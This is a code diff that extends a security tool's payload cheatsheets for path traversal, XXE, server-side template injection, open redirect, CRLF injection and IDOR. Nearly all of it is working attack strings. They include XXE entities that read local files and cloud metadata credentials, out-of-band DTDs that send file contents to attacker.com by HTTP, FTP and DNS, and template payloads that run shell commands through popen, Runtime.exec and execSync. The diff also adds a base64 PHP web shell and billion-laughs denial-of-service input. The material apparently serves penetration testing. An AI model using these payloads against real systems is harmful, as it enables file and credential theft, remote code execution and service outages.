+                            `data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjJ10pOz8+&c=id`,
                         ],
                     },
                 );
@@ -866,7 +1857,7 @@ export const securityTools: Tool[] = [
                     {
                         title: 'Windows Target Files',
                         description: `Traversal depth: ${depth}`,
-                        items: windowsFiles.slice(0, 6).map(f => `${winDots}${f}`),
+                        items: windowsFiles.slice(0, 16).map(f => `${winDots}${f}`),
                     },
                     {
                         title: 'Windows Encodings',
@@ -874,9 +1865,18 @@ export const securityTools: Tool[] = [
                             `..\\..\\..\\windows\\win.ini`,
                             `..%5c..%5c..%5cwindows%5cwin.ini`,
                             `..%255c..%255c..%255cwindows%255cwin.ini`,
+                            `..%c0%af..%c0%af..%c0%afwindows/win.ini`,
+                            `..%c1%9c..%c1%9c..%c1%9cwindows\\win.ini`,
                             `....\\\\....\\\\windows\\win.ini`,
+                            `..\\..\\.\\..\\..\\windows\\win.ini`,
                             `file:///c:/windows/win.ini`,
+                            `file://c:/windows/win.ini`,
                             `\\\\?\\c:\\windows\\win.ini (UNC)`,
+                            `\\\\.\\c:\\windows\\win.ini (device path)`,
+                            `C:\\Windows\\System32\\drivers\\etc\\hosts`,
+                            `..\\..\\..\\..\\..\\windows\\system32\\drivers\\etc\\hosts`,
+                            `IIS short-name: /aspnet~1/web.config`,
+                            `IIS short-name: /progra~1/`,
                         ],
                     },
                 );
@@ -913,6 +1913,8 @@ export const securityTools: Tool[] = [
                     items: [
                         `<?xml version="1.0"?>\n<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file://${file}">]>\n<foo>&xxe;</foo>`,
                         `<?xml version="1.0"?>\n<!DOCTYPE foo [<!ELEMENT foo ANY>\n<!ENTITY xxe SYSTEM "file://${file}">]>\n<foo>&xxe;</foo>`,
+                        `<?xml version="1.0"?>\n<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">]>\n<foo>&xxe;</foo>`,
+                        `<?xml version="1.0" encoding="UTF-8"?>\n<!DOCTYPE foo [<!ENTITY xxe PUBLIC "x" "file://${file}">]>\n<foo>&xxe;</foo>`,
                     ],
                 },
                 {
@@ -920,15 +1922,22 @@ export const securityTools: Tool[] = [
                     items: [
                         `<!ENTITY xxe SYSTEM "php://filter/read=convert.base64-encode/resource=${file}">`,
                         `<!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=${file}">`,
+                        `<!ENTITY xxe SYSTEM "php://filter/zlib.deflate/convert.base64-encode/resource=${file}">`,
                         `<!ENTITY xxe SYSTEM "expect://id">`,
+                        `<!ENTITY xxe SYSTEM "data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjJ10pOz8+">`,
                     ],
                 },
                 {
                     title: 'SSRF via XXE',
                     items: [
                         `<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/">`,
+                        `<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/iam/security-credentials/">`,
+                        `<!ENTITY xxe SYSTEM "http://100.100.100.200/latest/meta-data/">`,
                         `<!ENTITY xxe SYSTEM "http://localhost:8080/admin">`,
+                        `<!ENTITY xxe SYSTEM "http://127.0.0.1:9200/_search">`,
                         `<!ENTITY xxe SYSTEM "gopher://localhost:6379/_INFO">`,
+                        `<!ENTITY xxe SYSTEM "netdoc:///etc/passwd">`,
+                        `<!ENTITY xxe SYSTEM "jar:http://localhost:8080/x.jar!/">`,
                     ],
                 },
                 {
@@ -936,6 +1945,31 @@ export const securityTools: Tool[] = [
                     items: [
                         `<!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://attacker.com/evil.dtd">%xxe;]>`,
                         `<!DOCTYPE foo [<!ENTITY % file SYSTEM "file://${file}">\n<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://attacker.com/?x=%file;'>">\n%eval;%exfil;]>`,
+                        `<!DOCTYPE foo [<!ENTITY % file SYSTEM "file://${file}">\n<!ENTITY % dtd SYSTEM "http://attacker.com/evil.dtd">%dtd;]>`,
+                    ],
+                },
+                {
+                    title: 'Local DTD / No Outbound',
+                    items: [
+                        `<!DOCTYPE foo [<!ENTITY % local_dtd SYSTEM "file:///usr/share/xml/fontconfig/fonts.dtd">\n<!ENTITY % expr 'aaa)>\n<!ENTITY &#x25; file SYSTEM "file://${file}">\n<!ENTITY &#x25; eval "<!ENTITY &#x26;#x25; error SYSTEM &#x27;file:///nonexistent/&#x25;file;&#x27;>">\n&#x25;eval;\n&#x25;error;\n<!ELEMENT aa (bb'>\n%local_dtd;]>`,
+                        `<!DOCTYPE foo [<!ENTITY % local_dtd SYSTEM "file:///usr/share/xml/fontconfig/fonts.dtd">%local_dtd;]>`,
+                        `<!DOCTYPE foo [<!ENTITY % local_dtd SYSTEM "file:///usr/share/yelp/dtd/docbookx.dtd">%local_dtd;]>`,
+                    ],
+                },
+                {
+                    title: 'Document Formats (DOCX / XLSX / SVG)',
+                    items: [
+                        `DOCX/XLSX: unzip, edit word/document.xml or xl/sharedStrings.xml, inject DOCTYPE, rezip.`,
+                        `<?xml version="1.0"?>\n<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file://${file}">]>\n<svg xmlns="http://www.w3.org/2000/svg">&xxe;</svg>`,
+                        `<?xml version="1.0"?>\n<!DOCTYPE svg [<!ENTITY % file SYSTEM "file://${file}">\n<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://attacker.com/?x=%file;'>">\n%eval;%exfil;]>`,
+                    ],
+                },
+                {
+                    title: 'SAML / SOAP',
+                    items: [
+                        `SAML: inject DOCTYPE into the SAMLResponse XML, then reference &xxe; inside an AttributeValue.`,
+                        `<?xml version="1.0"?>\n<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file://${file}">]>\n<samlp:Response xmlns:samlp="urn:oasis:names:tc:SAML:2.0:protocol"><saml:AttributeValue>&xxe;</saml:AttributeValue></samlp:Response>`,
+                        `<?xml version="1.0"?>\n<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file://${file}">]>\n<soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body>&xxe;</soap:Body></soap:Envelope>`,
                     ],
                 },
             ];
@@ -946,6 +1980,8 @@ export const securityTools: Tool[] = [
                     items: [
                         `<!DOCTYPE foo [<!ENTITY % xxe SYSTEM "${oob}/xxe.dtd">%xxe;]>`,
                         `# Save as xxe.dtd on your server:\n<!ENTITY % file SYSTEM "file://${file}">\n<!ENTITY % eval "<!ENTITY &#x25; exfiltrate SYSTEM '${oob}/?data=%file;'>">\n%eval;\n%exfiltrate;`,
+                        `# FTP exfiltration (xxe.dtd):\n<!ENTITY % file SYSTEM "file://${file}">\n<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'ftp://${oob.replace(/^https?:\/\//, '')}/%file;'>">\n%eval;%exfil;`,
+                        `# DNS exfiltration (xxe.dtd):\n<!ENTITY % file SYSTEM "file://${file}">\n<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://%file;.attacker.example/'>">\n%eval;%exfil;`,
                     ],
                 });
             }
@@ -955,18 +1991,21 @@ export const securityTools: Tool[] = [
                     title: 'Error-Based XXE',
                     items: [
                         `<!ENTITY % file SYSTEM "file://${file}">\n<!ENTITY % eval "<!ENTITY &#x25; error SYSTEM 'file:///nonexistent/%file;'>">\n%eval;%error;`,
+                        `<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///nonexistent/${file}">]>\n<foo>&xxe;</foo>`,
                     ],
                 },
                 {
                     title: 'XInclude Attack',
                     items: [
                         `<foo xmlns:xi="http://www.w3.org/2001/XInclude">\n<xi:include parse="text" href="file://${file}"/></foo>`,
+                        `<foo xmlns:xi="http://www.w3.org/2001/XInclude">\n<xi:include parse="text" href="http://169.254.169.254/latest/meta-data/"/></foo>`,
                     ],
                 },
                 {
-                    title: 'SVG XXE',
+                    title: 'Denial of Service',
                     items: [
-                        `<?xml version="1.0"?>\n<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file://${file}">]>\n<svg xmlns="http://www.w3.org/2000/svg">&xxe;</svg>`,
+                        `Billion Laughs:\n<?xml version="1.0"?>\n<!DOCTYPE lolz [<!ENTITY lol "lol"><!ENTITY lol2 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;">\n<!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;">\n<!ENTITY lol4 "&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;">]>\n<lolz>&lol4;</lolz>`,
+                        `Quadratic Blowup: <!DOCTYPE foo [<!ENTITY a "aaaaaaaaaa"><!ENTITY b "&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;">]><foo>&b;</foo>`,
                     ],
                 },
             );
@@ -999,14 +2038,24 @@ export const securityTools: Tool[] = [
                 options: [
                     { label: 'All Engines', value: 'all' },
                     { label: 'Jinja2 (Python)', value: 'jinja2' },
+                    { label: 'Django (Python)', value: 'django' },
+                    { label: 'Tornado (Python)', value: 'tornado' },
+                    { label: 'Mako (Python)', value: 'mako' },
                     { label: 'Twig (PHP)', value: 'twig' },
+                    { label: 'Smarty (PHP)', value: 'smarty' },
                     { label: 'Freemarker (Java)', value: 'freemarker' },
                     { label: 'Velocity (Java)', value: 'velocity' },
-                    { label: 'Smarty (PHP)', value: 'smarty' },
-                    { label: 'Mako (Python)', value: 'mako' },
-                    { label: 'ERB (Ruby)', value: 'erb' },
+                    { label: 'Thymeleaf (Java)', value: 'thymeleaf' },
+                    { label: 'Spring SpEL (Java)', value: 'spel' },
                     { label: 'Pebble (Java)', value: 'pebble' },
-                    { label: 'Jade/Pug (Node)', value: 'jade' },
+                    { label: 'ERB (Ruby)', value: 'erb' },
+                    { label: 'Liquid (Ruby)', value: 'liquid' },
+                    { label: 'Nunjucks (Node)', value: 'nunjucks' },
+                    { label: 'Handlebars (Node)', value: 'handlebars' },
+                    { label: 'EJS (Node)', value: 'ejs' },
+                    { label: 'Pug (Node)', value: 'jade' },
+                    { label: 'Go Templates', value: 'go' },
+                    { label: 'Mustache', value: 'mustache' },
                 ],
             },
         ],
@@ -1033,6 +2082,13 @@ export const securityTools: Tool[] = [
                     "{{lipsum.__globals__.os.popen('id').read()}}",
                     "{{lipsum.__globals__.__builtins__['__import__']('os').popen('id').read()}}",
                     "{%for x in ().__class__.__base__.__subclasses__()%}{%if x.__name__=='catch_warnings'%}{{x()._module.__builtins__['__import__']('os').popen('id').read()}}{%endif%}{%endfor%}",
+                    "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+                    "{{get_flashed_messages.__globals__.__builtins__.open('/etc/passwd').read()}}",
+                    "{{request|attr('application')|attr('\\x5f\\x5fglobals\\x5f\\x5f')|attr('\\x5f\\x5fgetitem\\x5f\\x5f')('__builtins__')|attr('__getitem__')('__import__')('os')|attr('popen')('id')|attr('read')()}}",
+                    "{{''.__class__.__mro__[1].__subclasses__()[40]('/etc/passwd').read()}}",
+                    "{% print(7*7) %}",
+                    "{{url_for.__globals__['os'].popen('id').read()}}",
+                    "{{range.__init__.__globals__.__builtins__.__import__('os').popen('id').read()}}",
                 ],
                 'twig': [
                     '{{7*7}}',
@@ -1097,19 +2153,111 @@ export const securityTools: Tool[] = [
                 'jade': [
                     '#{7*7}',
                     '-var x = root.process.mainModule.require("child_process").execSync("id").toString()',
+                    '-var x = global.process.mainModule.require("child_process").execSync("id").toString()',
+                    '= 7*7',
+                    '#{root.process.mainModule.require("child_process").execSync("id").toString()}',
+                ],
+                'django': [
+                    '{{7*7}}',
+                    '{{settings.SECRET_KEY}}',
+                    '{{settings.DATABASES}}',
+                    '{{settings.ALLOWED_HOSTS}}',
+                    '{% debug %}',
+                    '{% load debug %}{% debug %}',
+                    '{{request.META}}',
+                    '{{request.META.SECRET_KEY}}',
+                ],
+                'tornado': [
+                    '{{7*7}}',
+                    "{{'7'*7}}",
+                    '{{handler.settings}}',
+                    '{% import os %}{{os.popen("id").read()}}',
+                    '{{handler.application.settings}}',
+                ],
+                'thymeleaf': [
+                    '${7*7}',
+                    "${T(java.lang.Runtime).getRuntime().exec('id')}",
+                    "${T(java.lang.Runtime).getRuntime().exec(new String[]{'/bin/sh','-c','id'})}",
+                    '__${T(java.lang.Runtime).getRuntime().exec("id")}__::.x',
+                    '[[${T(java.lang.Runtime).getRuntime().exec("id")}]]',
+                    '${T(org.springframework.util.StreamUtils).copyToString(T(java.lang.Runtime).getRuntime().exec("id").getInputStream(), T(java.nio.charset.StandardCharsets).UTF_8)}',
+                    '${#rt = @java.lang.Runtime@getRuntime()} ${#rt.exec("id")}',
+                ],
+                'spel': [
+                    '${7*7}',
+                    '#{7*7}',
+                    '*{7*7}',
+                    "${T(java.lang.Runtime).getRuntime().exec('id')}",
+                    "${new String(T(java.lang.Runtime).getRuntime().exec('id').getInputStream().readAllBytes())}",
+                    "${''.getClass().forName('java.lang.Runtime').getMethod('getRuntime').invoke(null).exec('id')}",
+                    "${T(org.apache.commons.io.IOUtils).toString(T(java.lang.Runtime).getRuntime().exec('id').getInputStream())}",
+                ],
+                'nunjucks': [
+                    '{{7*7}}',
+                    "{{''.constructor.constructor('return process')().mainModule.require('child_process').execSync('id')}}",
+                    "{{range.constructor('return process')().mainModule.require('child_process').execSync('id')}}",
+                    '{{cycler}}',
+                    '{{self}}',
+                    '{{[].constructor.constructor("return process")().mainModule.require("child_process").execSync("id")}}',
+                ],
+                'handlebars': [
+                    '{{7*7}}',
+                    '{{#with "s" as |string|}}{{string.sub}}{{/with}}',
+                    '{{#with "s" as |string|}}{{#with "e"}}{{#with split as |conslist|}}{{this.pop}}{{this.push (lookup string.sub "constructor")}}{{this.pop}}{{#with string.split as |codelist|}}{{this.pop}}{{this.push "return require(\'child_process\').execSync(\'id\');"}}{{this.pop}}{{#each conslist}}{{#with (string.sub.apply 0 codelist)}}{{this}}{{/with}}{{/each}}{{/with}}{{/with}}{{/with}}{{/with}}',
+                    '{{#with "s" as |string|}}{{#with "e"}}{{#with split as |conslist|}}{{this.pop}}{{this.push (lookup string.sub "constructor")}}{{this.pop}}{{#with string.split as |codelist|}}{{this.pop}}{{this.push "return process"}}{{this.pop}}{{#each conslist}}{{#with (string.sub.apply 0 codelist)}}{{this}}{{/with}}{{/each}}{{/with}}{{/with}}{{/with}}{{/with}}',
+                ],
+                'ejs': [
+                    '<%= 7*7 %>',
+                    "<%= process.mainModule.require('child_process').execSync('id') %>",
+                    "<%= global.process.mainModule.require('child_process').execSync('id') %>",
+                    "<%= require('child_process').execSync('id') %>",
+                ],
+                'liquid': [
+                    '{{7*7}}',
+                    "{{'7' | plus: 7}}",
+                    '{{settings}}',
+                    '{{self}}',
+                    "{% include 'file:///etc/passwd' %}",
+                    '{{shop}}',
+                    '{{customer}}',
+                ],
+                'go': [
+                    '{{.}}',
+                    '{{printf "%v" .}}',
+                    '{{range $k, $v := .}}{{$k}}={{$v}}{{end}}',
+                    '{{html .}}',
+                    '{{js .}}',
+                    '{{urlquery .}}',
+                ],
+                'mustache': [
+                    '{{7*7}}',
+                    '{{.}}',
+                    '{{#x}}{{/x}}',
+                    '{{>partial}}',
+                    '{{=<% %>=}}<%7*7%>',
                 ],
             };
 
             const engineLabels: Record<string, string> = {
                 jinja2: 'Jinja2 (Python)',
+                django: 'Django (Python)',
+                tornado: 'Tornado (Python)',
+                mako: 'Mako (Python)',
                 twig: 'Twig (PHP)',
+                smarty: 'Smarty (PHP)',
                 freemarker: 'Freemarker (Java)',
                 velocity: 'Velocity (Java)',
-                smarty: 'Smarty (PHP)',
-                mako: 'Mako (Python)',
-                erb: 'ERB (Ruby)',
+                thymeleaf: 'Thymeleaf (Java)',
+                spel: 'Spring SpEL (Java)',
                 pebble: 'Pebble (Java)',
-                jade: 'Jade/Pug (Node)',
+                erb: 'ERB (Ruby)',
+                liquid: 'Liquid (Ruby)',
+                nunjucks: 'Nunjucks (Node)',
+                handlebars: 'Handlebars (Node)',
+                ejs: 'EJS (Node)',
+                jade: 'Pug (Node)',
+                go: 'Go Templates',
+                mustache: 'Mustache',
             };
 
             const sections: CheatsheetSection[] = engine === 'all'
@@ -1137,27 +2285,125 @@ export const securityTools: Tool[] = [
         informational: true,
         inputs: [
             { name: 'target', type: 'text', label: 'Redirect Target', placeholder: 'https://evil.com', defaultValue: 'https://evil.com' },
+            {
+                name: 'category',
+                type: 'select',
+                label: 'Payload Category',
+                defaultValue: 'all',
+                options: [
+                    { label: 'All Categories', value: 'all' },
+                    { label: 'Basic Bypasses', value: 'basic' },
+                    { label: 'Encoding Bypasses', value: 'encoding' },
+                    { label: 'Domain / Path Tricks', value: 'domain' },
+                    { label: 'OAuth redirect_uri', value: 'oauth' },
+                    { label: 'Common Parameters', value: 'params' },
+                ],
+            },
         ],
         execute: async (inputs) => wrapTool(() => {
             const target = S(inputs.target) || 'https://evil.com';
+            const category = S(inputs.category, 'all');
+            const host = target.replace(/^https?:\/\//, '').replace(/\/.*$/, '');
 
-            const payloads = [
+            const basic = [
                 `//evil.com`,
+                `//evil.com/`,
                 `\\/\\/evil.com`,
                 `/\\evil.com`,
+                `/\\/evil.com`,
                 `//evil.com/%2f..`,
                 `https:evil.com`,
-                `http://legit.com@evil.com`,
-                `http://evil.com#legit.com`,
-                `http://evil.com?legit.com`,
-                target.replace('https://', '%68%74%74%70%73%3a%2f%2f'),
+                `https:/evil.com`,
+                `https:///evil.com`,
+                `////evil.com`,
+                `//evil.com\\@legit.com`,
+                `//legit.com\\@evil.com`,
+                `https://legit.com@evil.com`,
+                `https://evil.com#legit.com`,
+                `https://evil.com?legit.com`,
+                `https://evil.com\\@legit.com`,
+                `javascript:alert(document.domain)`,
+                `data:text/html,<script>location='https://evil.com'</script>`,
+                target,
             ];
 
-            return cheatsheetResult('Open Redirect Cheatsheet', [
-                { title: 'Bypass Payloads', items: payloads },
-            ], {
-                context: [{ label: 'Redirect Target', value: target }],
-                note: 'Test with: ?url=, ?redirect=, ?next=, ?return=',
+            const encoding = [
+                `%2f%2fevil.com`,
+                `%2F%2Fevil.com`,
+                `%5c%5cevil.com`,
+                `%68%74%74%70%3a%2f%2fevil.com`,
+                `%68%74%74%70%73%3a%2f%2fevil.com`,
+                `%2568%2574%2574%2570%253a%252f%252fevil.com`,
+                `https%3a%2f%2fevil.com`,
+                `https%253a%252f%252fevil.com`,
+                `%09//evil.com`,
+                `%0d%0a//evil.com`,
+                `https://evil.com%2f%2e%2e`,
+                `https://evil.com/%2e%2e/`,
+                `//evil.com/%09`,
+                `//evil.com/%00`,
+                `//evil.com%23.legit.com`,
+                `//evil.com%2f@legit.com`,
+            ];
+
+            const domain = [
+                `https://evil.com.legit.com`,
+                `https://legit.com.evil.com`,
+                `https://legit.com@evil.com`,
+                `https://evil.com#@legit.com`,
+                `https://evil.com?.legit.com`,
+                `https://evil.com&legit.com`,
+                `https://legit.com%00.evil.com`,
+                `https://evil.com%2elegit.com`,
+                `https://evil.com\\legit.com`,
+                `https://evil.com:80@legit.com`,
+                `https://evil.com:443#@legit.com`,
+                `https://legit.com/../evil.com`,
+                `https://legit.com/..%2fevil.com`,
+                `https://legit.com%2f..%2fevil.com`,
+                `https://evil.com/..;/legit.com`,
+                `https://evil.com;@legit.com`,
+            ];
+
+            const oauth = [
+                `redirect_uri=https://evil.com`,
+                `redirect_uri=https://legit.com@evil.com`,
+                `redirect_uri=https://legit.com.evil.com`,
+                `redirect_uri=https://legit.com/../evil.com`,
+                `redirect_uri=https://legit.com%2f..%2fevil.com`,
+                `redirect_uri=https://evil.com#@legit.com`,
+                `redirect_uri=https://evil.com?x=legit.com`,
+                `redirect_uri=https://evil.com\\@legit.com`,
+                `redirect_uri=//evil.com`,
+                `redirect_uri=/\evil.com`,
+                `redirect_uri=https://legit.com%00.evil.com`,
+                `redirect_uri=https://legit.com%09.evil.com`,
+                `redirect_uri=https://legit.com%0d%0aLocation:%20https://evil.com`,
+                `redirect_uri=https://evil.com&response_type=token`,
+                `redirect_uri=https://evil.com/oauth/callback`,
+            ];
+
+            const params = [
+                'url=', 'redirect=', 'redirect_uri=', 'redirect_url=', 'next=', 'return=',
+                'returnUrl=', 'return_url=', 'returnTo=', 'return_to=', 'continue=', 'continueUrl=',
+                'dest=', 'destination=', 'target=', 'to=', 'goto=', 'out=', 'link=', 'href=',
+                'callback=', 'callbackUrl=', 'success=', 'failure=', 'checkout_url=', 'image_url=',
+                'view=', 'forward=', 'service=', 'u=', 'r=', 'q=',
+            ];
+
+            const sections: CheatsheetSection[] = [];
+            if (category === 'all' || category === 'basic') sections.push({ title: 'Basic Bypasses', items: basic });
+            if (category === 'all' || category === 'encoding') sections.push({ title: 'Encoding Bypasses', items: encoding });
+            if (category === 'all' || category === 'domain') sections.push({ title: 'Domain / Path Tricks', items: domain });
+            if (category === 'all' || category === 'oauth') sections.push({ title: 'OAuth redirect_uri', items: oauth });
+            if (category === 'all' || category === 'params') sections.push({ title: 'Common Parameters', items: params });
+
+            return cheatsheetResult('Open Redirect Cheatsheet', sections, {
+                context: [
+                    { label: 'Redirect Target', value: target },
+                    { label: 'Host', value: host },
+                ],
+                note: 'Test with: ?url=, ?redirect=, ?next=, ?return= — then vary encoding and host placement.',
             });
         }, { label: 'Open Redirect' }),
     },
@@ -1186,6 +2432,9 @@ export const securityTools: Tool[] = [
                     { label: 'Response Splitting', value: 'splitting' },
                     { label: 'Encoded Variations', value: 'encoded' },
                     { label: 'Request Smuggling', value: 'smuggling' },
+                    { label: 'Injection Points', value: 'points' },
+                    { label: 'Impact / Exploitation', value: 'impact' },
+                    { label: 'HTTP/2 & HTTP/3', value: 'http2' },
                 ],
             },
         ],
@@ -1201,9 +2450,16 @@ export const securityTools: Tool[] = [
                         '%0d',
                         '%0d%0a%0d%0a',
                         '%0d%0a%09',
+                        '%0d%0a%20',
+                        '%0a%0d',
+                        '%0d%0a%0d%0a%0d%0a',
                         '\\r\\n',
                         '\\r',
                         '\\n',
+                        '\\r\\n\\r\\n',
+                        '\r\n',
+                        '\n',
+                        '\r',
                     ]
                 },
                 'headers': {
@@ -1211,12 +2467,20 @@ export const securityTools: Tool[] = [
                     items: [
                         '%0d%0aSet-Cookie:crlf=injection',
                         '%0d%0aSet-Cookie:session=attacker%0d%0a',
+                        '%0d%0aSet-Cookie:session=attacker;Path=/;Domain=.legit.com',
                         '%0d%0aX-Injected-Header:value',
                         '%0d%0aLocation:https://evil.com',
                         '%0d%0aContent-Type:text/html',
                         '%0d%0aContent-Length:0',
+                        '%0d%0aContent-Length:999',
                         '%0d%0aX-XSS-Protection:0',
+                        '%0d%0aX-Content-Type-Options:',
                         '%0d%0aAccess-Control-Allow-Origin:*',
+                        '%0d%0aAccess-Control-Allow-Credentials:true',
+                        '%0d%0aCache-Control:no-cache',
+                        '%0d%0aRefresh:0;url=https://evil.com',
+                        '%0d%0aContent-Security-Policy:default-src *',
+                        '%0d%0aStrict-Transport-Security:max-age=0',
                     ]
                 },
                 'splitting': {
@@ -1225,6 +2489,9 @@ export const securityTools: Tool[] = [
                         '%0d%0a%0d%0a<html><script>alert(1)</script></html>',
                         '%0d%0aContent-Type:text/html%0d%0a%0d%0a<script>alert(1)</script>',
                         '%0d%0aContent-Length:35%0d%0a%0d%0a<html>Injected</html>',
+                        '%0d%0a%0d%0aHTTP/1.1 200 OK%0d%0aContent-Type:text/html%0d%0a%0d%0a<script>alert(document.domain)</script>',
+                        '%0d%0a%0d%0a<img src=x onerror=alert(1)>',
+                        '%0d%0aContent-Type:text/html%0d%0a%0d%0a<svg onload=alert(1)>',
                     ]
                 },
                 'encoded': {
@@ -1232,16 +2499,74 @@ export const securityTools: Tool[] = [
                     items: [
                         '%E5%98%8A%E5%98%8D (UTF-8 encoded)',
                         '%c0%8d%c0%8a (Overlong UTF-8)',
+                        '%c0%8a%c0%8d (Overlong UTF-8 v2)',
                         '%%0d%%0a (Double URL encode)',
                         '%250d%250a (Double URL encode v2)',
                         '%25%30%64%25%30%61 (Triple encode)',
                         '%u000d%u000a (Unicode)',
+                        '%u000d%u000a%u000d%u000a (Unicode x2)',
+                        '%0d%0a (raw)',
+                        '%0D%0A (uppercase)',
+                        '\\x0d\\x0a (hex)',
+                        '\\015\\012 (octal)',
+                        '%ef%bc%8d%ef%bc%8a (fullwidth)',
+                        '&#13;&#10; (HTML entity)',
+                        '%0d%0a%20 (with space)',
                     ]
                 },
                 'smuggling': {
                     title: 'HTTP Request Smuggling via CRLF',
                     items: [
                         'GET / HTTP/1.1%0d%0aHost: attacker.com%0d%0a%0d%0aGET /admin HTTP/1.1',
+                        'GET / HTTP/1.1%0d%0aHost: legit.com%0d%0aContent-Length:0%0d%0a%0d%0aGET /admin HTTP/1.1%0d%0aHost: legit.com',
+                        'POST / HTTP/1.1%0d%0aHost: legit.com%0d%0aTransfer-Encoding:chunked%0d%0a%0d%0a0%0d%0a%0d%0aGET /admin HTTP/1.1',
+                        'GET /%0d%0aHost: attacker.com HTTP/1.1',
+                        'GET / HTTP/1.1%0d%0aHost: attacker.com%0d%0aX-Forwarded-Host: attacker.com',
+                        'GET /?x=%0d%0aHost:attacker.com HTTP/1.1',
+                    ]
+                },
+                'points': {
+                    title: 'Injection Points',
+                    items: [
+                        'URL path and query string (?url=, ?redirect=, ?next=)',
+                        'Host header and X-Forwarded-Host / X-Forwarded-For',
+                        'Referer and Origin headers',
+                        'User-Agent, Accept-Language, Cookie values',
+                        'Set-Cookie name/value reflection',
+                        'Redirect Location header construction',
+                        'Filename in Content-Disposition',
+                        'HTTP/2 pseudo-headers (:path, :authority)',
+                        'WebSocket handshake headers',
+                        'Proxy/CDN forwarded headers',
+                        'Email headers (Subject, From, To)',
+                        'Log lines rendered into admin panels',
+                    ]
+                },
+                'impact': {
+                    title: 'Impact / Exploitation',
+                    items: [
+                        'Response splitting → stored/reflected XSS',
+                        'Session fixation via injected Set-Cookie',
+                        'Cache poisoning (inject headers into cached response)',
+                        'Open redirect via injected Location',
+                        'CORS bypass via injected Access-Control-Allow-Origin',
+                        'Request smuggling → auth bypass / desync',
+                        'Security header removal (CSP, HSTS, X-Frame-Options)',
+                        'Log injection / forged log entries',
+                        'Email header injection → spam / spoofing',
+                        'CRLF in SMTP → additional recipients / body injection',
+                    ]
+                },
+                'http2': {
+                    title: 'HTTP/2 & HTTP/3',
+                    items: [
+                        'HTTP/2 forbids CR/LF in header values — servers may reject or normalize.',
+                        'H2.CL / H2.TE: inject Content-Length / Transfer-Encoding via pseudo-header confusion.',
+                        'Header name injection: use :path with %0d%0a where proxies downgrade to HTTP/1.1.',
+                        'HPACK / QPACK decoding differences between front-end and back-end.',
+                        'HTTP/3 (QUIC) header validation varies by implementation.',
+                        'Test downgrade paths: H2 → H1 reverse proxy → origin.',
+                        'Try \\r\\n, %0d%0a, and Unicode line separators (U+2028, U+2029).',
                     ]
                 }
             };
@@ -1253,6 +2578,9 @@ export const securityTools: Tool[] = [
                 splitting: 'Response Splitting',
                 encoded: 'Encoded Variations',
                 smuggling: 'Request Smuggling',
+                points: 'Injection Points',
+                impact: 'Impact / Exploitation',
+                http2: 'HTTP/2 & HTTP/3',
             };
 
             const selected: CheatsheetSection[] = category === 'all'
@@ -1305,7 +2633,11 @@ export const securityTools: Tool[] = [
                     { label: 'Path Traversal IDs', value: 'path' },
                     { label: 'Header Bypasses', value: 'headers' },
                     { label: 'GraphQL IDOR', value: 'graphql' },
+                    { label: 'Mass Assignment', value: 'mass' },
+                    { label: 'Forced Browsing / Discovery', value: 'forced' },
+                    { label: 'Object Types', value: 'objects' },
                     { label: 'Vulnerable Parameters', value: 'params' },
+                    { label: 'Testing Checklist', value: 'checklist' },
                 ],
             },
         ],
@@ -1324,17 +2656,31 @@ export const securityTools: Tool[] = [
                         '/api/user/123 → /api/user/999999 (high number)',
                         '/api/user/123 → /api/user/00123 (zero-padded)',
                         '/api/user/123 → /api/user/123.0 (float)',
+                        '/api/user/123 → /api/user/123.5 (float)',
+                        '/api/user/123 → /api/user/123%00 (null byte)',
+                        '/api/user/123 → /api/user/123%20 (trailing space)',
+                        '/api/user/123 → /api/user/123/ (trailing slash)',
+                        '/api/user/123 → /api/user/+123 (plus sign)',
+                        '/api/user/123 → /api/user/0x7b (hex)',
+                        '/api/user/123 → /api/user/0123 (octal-ish)',
+                        '/api/user/123 → /api/user/1234567890123456789 (overflow)',
+                        'Enumerate 1..N with ffuf/wfuzz/Intruder',
                     ]
                 },
                 'encoded': {
                     title: 'Encoded/Hashed ID Attacks',
                     items: [
                         'Base64: MTIz → decode to 123, change, re-encode',
+                        'Base64 URL-safe: MTIz → decode, modify, re-encode',
                         'Hex: 0x7B → decode, modify, re-encode',
                         'MD5: Enumerate md5(1), md5(2), md5(3)...',
+                        'SHA1: Enumerate sha1(1), sha1(2), sha1(3)...',
                         'UUID v1: Extract timestamp, generate nearby UUIDs',
+                        'UUID v4: Check if it is actually random or predictable',
                         'JWT: Decode payload, modify user_id, re-sign',
                         'Encrypted IDs: Check for ECB mode patterns',
+                        'Hashids: Brute-force salt / alphabet',
+                        'Signed IDs: Check for HMAC bypass or algorithm confusion',
                     ]
                 },
                 'pollution': {
@@ -1343,8 +2689,13 @@ export const securityTools: Tool[] = [
                         '?user_id=123&user_id=456 (duplicate param)',
                         '?user_id[]=123&user_id[]=456 (array)',
                         '?user_id=123,456 (comma separated)',
+                        '?user_id=123|456 (pipe separated)',
                         'POST: user_id=123 + GET: ?user_id=456',
                         'JSON: {"user_id":123,"user_id":456}',
+                        'JSON: {"user_id":123,"user_id":{"$ne":null}}',
+                        'JSON: {"user_id":[123,456]}',
+                        'Nested: {"user":{"id":123},"user":{"id":456}}',
